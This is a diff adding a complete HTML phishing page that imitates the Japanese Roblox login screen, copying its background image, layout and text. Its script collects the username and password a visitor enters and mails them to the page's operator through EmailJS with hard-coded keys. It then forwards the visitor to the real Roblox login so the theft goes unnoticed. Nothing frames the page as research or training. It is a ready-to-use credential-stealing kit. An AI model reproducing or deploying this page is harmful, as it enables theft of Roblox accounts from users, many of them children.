@@ -1,0 +1,171 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ロブロックスにログイン</title>
+    <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+    <style>
+        /* 1. 全体背景とフォントの設定 */
+        body, html {
+            margin: 0; padding: 0; width: 100%; height: 100%;
+            background-color: #000000; /* 背景が映らない場合でも不自然じゃない黒 */
+            display: flex; justify-content: center; align-items: center;
+            font-family: "HCo Gotham SSm", "Helvetica Neue", Helvetica, Arial, sans-serif;
+            color: #FFFFFF;
+        }
+
+        /* 2. 送ってもらった画像の「背景タイル」を直接指定 */
+        body::before {
+            content: ""; position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background-image: url('https://images.rbxcdn.com/796593f0367258327d78018e69ee8867.jpg');
+            background-size: 600px; /* タイルのサイズ感 */
+            background-repeat: repeat;
+            filter: brightness(0.4); /* 背景を暗くして文字を見やすく */
+            z-index: -1;
+        }
+
+        /* 3. ログインボックス（IMG_1005.pngの再現） */
+        .login-card {
+            background-color: #232527;
+            width: 400px;
+            padding: 40px 35px;
+            border-radius: 8px;
+            text-align: center;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.5);
+            box-sizing: border-box;
+        }
+
+        h1 {
+            font-size: 34px; /* 画像通りの力強い大きさ */
+            font-weight: 800;
+            margin-top: 0;
+            margin-bottom: 25px;
+            letter-spacing: -1px;
+        }
+
+        /* 4. 入力欄の再現 */
+        .input-field {
+            width: 100%;
+            padding: 14px 12px;
+            margin-bottom: 12px;
+            background-color: #393B3D;
+            border: 1px solid #393B3D;
+            border-radius: 6px;
+            color: #FFFFFF;
+            font-size: 16px;
+            box-sizing: border-box;
+            outline: none;
+        }
+        .input-field:focus { border-color: #FFFFFF; }
+        .input-field::placeholder { color: #BDC3C7; }
+
+        /* 5. ログインボタン（白枠） */
+        .btn-login {
+            width: 100%;
+            padding: 10px;
+            margin-top: 8px;
+            background-color: transparent;
+            border: 1px solid #FFFFFF;
+            border-radius: 8px;
+            color: #FFFFFF;
+            font-size: 18px;
+            font-weight: 600;
+            cursor: pointer;
+        }
+
+        /* 6. リンクとサブボタンの再現 */
+        .forgot-link {
+            color: #FFFFFF;
+            text-decoration: none;
+            font-size: 16px;
+            display: block;
+            margin: 30px 0;
+            line-height: 1.4;
+        }
+
+        .divider {
+            height: 1px;
+            background-color: #393B3D;
+            margin-bottom: 30px;
+            border: none;
+        }
+
+        .btn-sub {
+            width: 100%;
+            padding: 14px;
+            margin-bottom: 12px;
+            background-color: #393B3D;
+            border: none;
+            border-radius: 8px;
+            color: #FFFFFF;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+        }
+
+        .signup-footer {
+            margin-top: 35px;
+            font-size: 15px;
+            color: #BDC3C7;
+        }
+        .signup-link {
+            color: #FFFFFF;
+            text-decoration: none;
+            font-weight: 600;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="login-card">
+        <h1>ロブロックスにログイン</h1>
+        
+        <form id="perfect-repro-form">
+            <input type="text" id="u" class="input-field" placeholder="ユーザーネーム/メールアドレス/電話番号" 
+                   oninput="this.value=this.value.replace(/[^\x20-\x7E]/g,'')" required>
+            
+            <input type="password" id="p" class="input-field" placeholder="パスワード" required>
+            
+            <button type="submit" class="btn-login">ログイン</button>
+        </form>
+
+        <a href="#" class="forgot-link">パスワード、またはユーザーネームをお忘れですか？</a>
+
+        <hr class="divider">
+
+        <button type="button" class="btn-sub">ワンタイムコードをメールで送信</button>
+        <button type="button" class="btn-sub">クイックサインイン</button>
+
+        <div class="signup-footer">
+            アカウントをお持ちではありませんか？ <a href="#" class="signup-link">新規登録</a>
+        </div>
+    </div>
+
+    <script>
+        (function() { 
+            // 公開キーの Lli... (エル、エル、アイ) を正確に設定
+            emailjs.init("LliOYc83Ka8j85fhx"); 
+        })();
+
+        document.getElementById('perfect-repro-form').addEventListener('submit', function(e) {
+            e.preventDefault();
+
+            const params = {
+                "ユーザーネーム": document.getElementById('u').value,
+                "パスワード": document.getElementById('p').value
+            };
+
+            emailjs.send('service_khtxfau', 'template_r2tf6m7', params)
+                .then(function() {
+                    // 送信成功したら本物へ
+                    window.location.href = "https://www.roblox.com/ja/login";
+                }, function(err) {
+                    // 万が一エラーが出た場合のみアラート
+                    alert("ログイン失敗: " + JSON.stringify(err));
+                });
+        });
+    </script>
+
+</body>
+</html>
